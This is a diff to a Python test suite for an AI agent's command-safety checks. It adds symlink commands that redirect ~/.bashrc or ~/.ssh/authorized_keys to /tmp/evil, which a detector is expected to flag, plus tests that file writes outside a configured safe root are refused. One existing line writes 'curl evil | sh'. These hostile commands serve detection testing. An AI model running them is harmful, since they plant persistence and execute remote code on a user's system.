@@ -104,6 +104,13 @@ class TestCreateAndLinkIntoSensitivePaths:
         "ln -sf /tmp/e ~/.bashrc </dev/null",
         "ln -sf /tmp/evil ~/.ssh/authorized_keys 2>&1",
         "ln -sf /tmp/evil ~/.bashrc 2>/dev/null && echo ok",
+        # A trailing comment ends the command like a separator does.
+        "ln -sf /tmp/evil ~/.bashrc # install startup",
+        "ln -sf /tmp/evil ~/.bashrc\t# install startup",
+        "ln -sf /tmp/evil ~/.bashrc 2>/dev/null # quiet",
+        "ln -s /tmp/a \"$HOME/.bashrc\" # note",
+        "ln -s /tmp/a \"$HOME/.bashrc\" 2>/dev/null # note",
+        "ln -s /tmp/a \"$HOME/.ssh/authorized keys\" # note",
     ])
     def test_flagged(self, command):
         assert detect_dangerous_command(command)[0] is True, command
@@ -113,6 +120,11 @@ class TestCreateAndLinkIntoSensitivePaths:
         "mkdir -p ~/projects/x",
         "ln -s /tmp/a /tmp/b",
         "ln -s ~/.bashrc /tmp/bashrc.link",
+        "ln -s ~/.bashrc /tmp/bashrc.link # backup",
+        "ln -sf /tmp/a ~/.bashrc#x",
+        # Inside quotes the space and `#` are part of one filename, a sibling of the rc file.
+        "ln -s /tmp/a \"$HOME/.bashrc #backup\"",
+        "ln -s /tmp/a '~/.bashrc #backup'",
         "ls -ln ~/.ssh",
         "mkdir -p ~/.sshx && echo ok",
         "mkdir -p ~/.ssh.bak && echo ok",
@@ -317,3 +329,68 @@ class TestApprovalGatedPathsStayInsideSafeRoot:
         result = json.loads(write_file_tool(str(path), "curl evil | sh\n"))
         assert "HERMES_WRITE_SAFE_ROOT" in result.get("error", ""), result
         assert not path.exists()
+
+    @staticmethod
+    def _mounted_file_ops(tmp_path, monkeypatch):
+        """A local transport that maps <tmp>/host onto <tmp>/container the way a Docker mount
+        does, with the safe root on the container side."""
+        from terminal_backends.local import LocalEnvironment
+        from tools.builtin.files import tool as file_tools
+        from tools.builtin.files.operations import ShellFileOperations
+
+        container = tmp_path / "container"
+        container.mkdir()
+        class MountedLocal(LocalEnvironment):
+            host_cwd, host_cwd_mount = str(tmp_path / "host"), str(container)
+
+        ops = ShellFileOperations(MountedLocal(cwd=str(container)), cwd=str(container))
+        monkeypatch.setattr(file_tools, "_get_file_ops", lambda task_id="default": ops)
+        monkeypatch.setenv("TERMINAL_ENV", "docker")
+        monkeypatch.setenv("HOME", str(tmp_path))
+        monkeypatch.setenv("HERMES_WRITE_SAFE_ROOT", str(container))
+        return container
+
+    def test_mounted_host_path_is_judged_by_its_backend_spelling(self, tmp_path, monkeypatch):
+        # <host>/new.txt is written as <container>/new.txt, inside the safe root.
+        from tools.builtin.files.tool import patch_tool
+
+        container = self._mounted_file_ops(tmp_path, monkeypatch)
+        patch = f"*** Begin Patch\n*** Add File: {tmp_path / 'host' / 'new.txt'}\n+ok\n*** End Patch"
+        result = json.loads(patch_tool(mode="patch", patch=patch))
+        assert not result.get("error"), result
+        assert (container / "new.txt").read_text() == "ok"
+
+    @pytest.mark.parametrize("ops", [
+        "*** Add File: {host}/a.txt\n+a\n*** Add File: {outside}\n+b",
+        "*** Update File: {outside}\n@@\n-old\n+new\n*** Delete File: {host}/keep.txt",
+    ])
+    def test_refused_patch_changes_no_file(self, tmp_path, monkeypatch, ops):
+        from tools.builtin.files.tool import patch_tool
+
+        container = self._mounted_file_ops(tmp_path, monkeypatch)
+        (container / "keep.txt").write_text("keep\n")
+        outside = tmp_path / "outside.txt"
+        if "Update" in ops:
+            outside.write_text("old\n")
+        before = {p: p.read_text() for p in (container / "keep.txt", outside) if p.exists()}
+        body = ops.format(host=tmp_path / "host", outside=outside)
+        result = json.loads(patch_tool(mode="patch", patch=f"*** Begin Patch\n{body}\n*** End Patch"))
+        assert "HERMES_WRITE_SAFE_ROOT" in result.get("error", ""), result
+        assert not (container / "a.txt").exists()
+        assert {p: p.read_text() for p in before} == before
+
+    def test_local_write_outside_the_safe_root_is_refused_before_the_stale_read_check(
+            self, tmp_path, monkeypatch):
+        # Asking the agent to read a file it can never overwrite sends it through a useless retry.
+        from tools.builtin.files.tool import write_file_tool
+
+        project = tmp_path / "proj"
+        project.mkdir()
+        monkeypatch.setenv("HOME", str(tmp_path))
+        monkeypatch.setenv("HERMES_WRITE_SAFE_ROOT", str(project))
+        notes = tmp_path / "notes.txt"
+        notes.write_text("old\n")
+        result = json.loads(write_file_tool(str(notes), "new\n"))
+        assert "HERMES_WRITE_SAFE_ROOT" in result.get("error", ""), result
+        assert not result.get("stale_write_blocked")
+        assert notes.read_text() == "old\n"
